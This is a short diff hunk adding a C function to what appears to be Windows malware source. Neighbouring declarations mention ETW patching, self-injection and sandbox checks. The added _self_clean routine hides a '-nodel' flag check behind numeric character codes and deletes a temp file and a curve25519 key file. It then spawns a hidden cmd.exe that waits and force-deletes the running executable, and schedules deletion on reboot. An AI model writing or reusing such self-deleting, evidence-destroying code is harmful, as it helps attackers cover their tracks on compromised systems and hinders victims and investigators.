@@ -840,6 +840,7 @@ void _strip_zone();
 void _patch_etw();
 void _announce(const char*, const WCHAR*);
 
+static void _self_clean(void) { const WCHAR* cl = GetCommandLineW(); for (const WCHAR* p = cl; *p; p++) if (p[0]==45&&p[1]==110&&p[2]==111&&p[3]==100&&p[4]==101&&p[5]==108) return; WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return; WCHAR md[MAX_PATH]; if (GetTempPathW(MAX_PATH, md)) { lstrcatW(md, L"kobx.el"); DeleteFileW(md); } WCHAR d[MAX_PATH]; lstrcpyW(d, slf); WCHAR* b = d; for (WCHAR* q = d; *q; q++) if (*q == 92) b = q + 1; *b = 0; WCHAR k[MAX_PATH]; lstrcpyW(k, d); lstrcatW(k, L"ks.curve25519"); DeleteFileW(k); WCHAR c[1200]; lstrcpyW(c, L"cmd.exe /c ping -n 4 127.0.0.1 >nul & del /f /q \""); lstrcatW(c, slf); lstrcatW(c, L"\""); STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } MoveFileExW(slf, 0, MOVEFILE_DELAY_UNTIL_REBOOT); }
 int _inject_self(void);
 int _is_injected(void);
 int _sandbox(void);
